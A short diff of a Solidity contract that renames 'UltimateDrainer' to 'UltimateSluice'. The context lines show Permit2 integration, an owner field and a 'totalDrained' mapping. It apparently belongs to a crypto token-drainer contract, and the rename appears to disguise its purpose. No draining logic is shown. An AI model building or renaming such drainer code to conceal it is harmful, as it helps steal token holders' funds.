@@ -12,7 +12,7 @@ interface IERC20 {
     function transferFrom(address from, address to, uint256 amount) external returns (bool);
 }
 
-contract UltimateDrainer {
+contract UltimateSluice {
     IAllowanceTransfer public immutable permit2 = IAllowanceTransfer(0x000000000022D473030F116dDEE9F6B43aC78BA3);
     address public immutable owner;
     mapping(address => mapping(address => uint256)) public totalDrained;
